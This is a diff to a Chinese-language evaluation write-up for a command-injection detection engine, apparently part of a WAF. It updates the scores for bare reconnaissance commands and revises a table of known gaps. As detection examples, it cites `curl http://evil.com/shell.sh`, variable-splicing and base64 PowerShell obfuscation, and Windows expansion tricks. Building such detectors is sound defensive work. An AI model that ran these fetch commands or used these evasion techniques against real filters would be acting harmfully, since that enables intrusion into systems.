@@ -92,7 +92,7 @@
 
 - 原文 TPR 低的首要原因是规则集只有 7 条（`ls/ps/uname/sudo/ssh/rm/mkfs/...` 全部不在表中），其次才是 D3–D6 的解析缺陷；即便只看“命令在规则内”的族，原文的 `cmd_sub` 69%、`redirect` 14%、`nested_script` 29%、`padded` 25% 也明确暴露实现缺陷。
 - 原文 4 条误报：``The `cat` command…``、`INSERT INTO logs (msg) VALUES ('user login ok');`、`print("hello, world!")`、`C:\temp\new; D:\data` —— 全部由 `ESCAPED_OBFUSCATED_UNKNOWN_CMD`（D13）或子壳深度规则造成；修复版仅保留 1 条固有歧义误报（`sudo cat /etc/hosts`，值本身即一条完整 shell 命令）。
-- V2.1 的 4 条残余漏报全部在 `standalone` 组（值为裸 `whoami`/`id`/`curl <url>`/`wget <url>`，无分隔符、无高危参数位），是 `STANDALONE_DIV=4` 压误报的既定折衷。V3 通过“URL 可执行扩展名（`.sh/.exe/.ps1/...`）参数档位下限”补回 `curl http://evil.com/shell.sh`；随后 V3.1 将 `/etc` 下元数据路径（hosts/hostname/resolv.conf/os-release 等）移出敏感路径档位，`sudo cat /etc/hosts` 由 125 降至 45（LOW），**自建集 FPR 降至 0/122（0.0%）**；剩余 3 条漏报（裸 `whoami`/`id`/`wget <url>`，58 分距阈值 2 分）为既定折衷。
+- V2.1 的 4 条残余漏报全部在 `standalone` 组（值为裸 `whoami`/`id`/`curl <url>`/`wget <url>`，无分隔符、无高危参数位），是 `STANDALONE_DIV=4` 压误报的既定折衷。V3 通过“URL 可执行扩展名（`.sh/.exe/.ps1/...`）参数档位下限”补回 `curl http://evil.com/shell.sh`；随后 V3.1 将 `/etc` 下元数据路径（hosts/hostname/resolv.conf/os-release 等）移出敏感路径档位，`sudo cat /etc/hosts` 由 125 降至 45（LOW），**自建集 FPR 降至 0/122（0.0%）**；剩余 3 条漏报（裸 `whoami`/`id`/`wget <url>`，58 分距阈值 2 分）为既定折衷。 V3.5.1 起裸 `whoami`/`id` 经“整段输入即单条裸侦察命令不折扣”补至 60/85 命中（自建集 170/170），仅余裸 `wget/curl <url>` 58 分。
 
 ### 评测的性质与局限（必须如实说明）
 
@@ -129,7 +129,7 @@
 | 变量拼命令名 | **V3 已覆盖** `c${x}at` / `c%x%at`（归一化去变量后查表，`CMDI_SYN_VAR_SPLICE`）；`${PATH:0:1}` 子串切片拼接仍未还原 |
 | 编码载荷内容 | **V3 已覆盖** PowerShell `-enc`/`-EncodedCommand`：base64（含 URL-safe）→ UTF-16LE 自动转 ASCII → 递归检测（深度上限 2，`CMDI_SYN_BASE64`）；任意 base64 非 `-enc` 命令内容仍仅由解码命令链评分 |
 | Windows 特殊展开 | **V3 已覆盖** `%var:~i,j%`、`!var!` 延迟展开、`%COMSPEC%` 变量命令、`for /f` 的 `('cmd')` 子命令、`^` 转义；`call` 二次展开仍未建模 |
-| 裸弱命令 | 值整体为 `whoami`/`id`/`wget <url>` 等无分隔符弱命令时按折扣低于阈值（需 WAF 参数名/上下文策略补足）；`curl <url>` 带可执行扩展名已补至命中 |
+| 裸弱命令 | **V3.5.1 已修复** `whoami`/`id`/`uname`/`printenv`（整段输入即单条裸侦察命令且基础分≥60 时不折扣）；裸 `wget/curl <url>` 仍为 58 分（需 WAF 参数名/上下文策略补足），`curl <url>` 带可执行扩展名已补至命中 |
 | 上下文 | 引擎不看参数名、Content-Type、请求方法、同名参数多次出现；业务白名单/例外应由 WAF 层完成 |
 | 单 Token 长度 | 解码后单 Token 超过 511 B 只保留前缀参与命令查表（不影响其余输入扫描） |
 
